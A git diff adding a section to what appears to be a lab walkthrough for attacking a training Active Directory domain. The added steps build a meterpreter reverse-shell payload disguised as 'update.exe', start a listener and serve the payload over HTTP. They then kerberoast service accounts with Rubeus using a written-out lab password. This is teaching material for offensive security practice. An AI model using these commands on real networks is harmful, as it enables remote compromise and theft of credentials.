@@ -119,9 +119,51 @@ Remote Desktop:<br>
 ```
 
 # Part 2 - Foothold and Roast
+**Goal:** execute code on the workstation that connects out to you and gives you an interactive agent.
 ## Initial Access: RAT
-## Recon from the Foothold
+Build the payload
+```
+# Kali
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=4444 -f exe -o update.exe
+```
+Start the listener
+```
+# Kali
+msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST 192.168.77.60; set LPORT 4444; run -j'
+```
+Open http server:
+```
+# Kali
+cd /tmp && python3 -m http.server 8080
+```
+
+**On the RDP**:<br>
+Open browser --> `http://192.168.77.60:8080/update.exe` --> download --> run<br>
+
+Session opened:<br>
+<img width="865" height="223" alt="{7577A1E8-145E-4400-B7BB-3DBD5116EC22}" src="https://github.com/user-attachments/assets/04bcc751-6cfb-4ef3-9999-8582c4b80490" /><br>
+
+Verification:<br>
+```
+meterpreter > sysinfo
+meterpreter > getuid
+```
+Expected Output:<br>
+<img width="445" height="226" alt="{B26BCA9C-F432-4174-B28B-6BE0FF84C7F3}" src="https://github.com/user-attachments/assets/dd037570-70ab-474d-8a00-7f60f17d7309" /><br>
+
 ## Kerberoasting
+In the RDP, run Rubeus:
+```
+C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws08.local\student01 /credpassword:ChamplainWaze! /nowrap
+```
+It should return 3 hashes. Copy those hashes into a file on Kali at `/tmp/tgs.txt`
+
+Hashes:
+```
+svc_sql: 
+svc_iis: 
+svc_backup: 
+```
 ## Cracking the Hashes
 
 # Part 3 - Forged Tickets
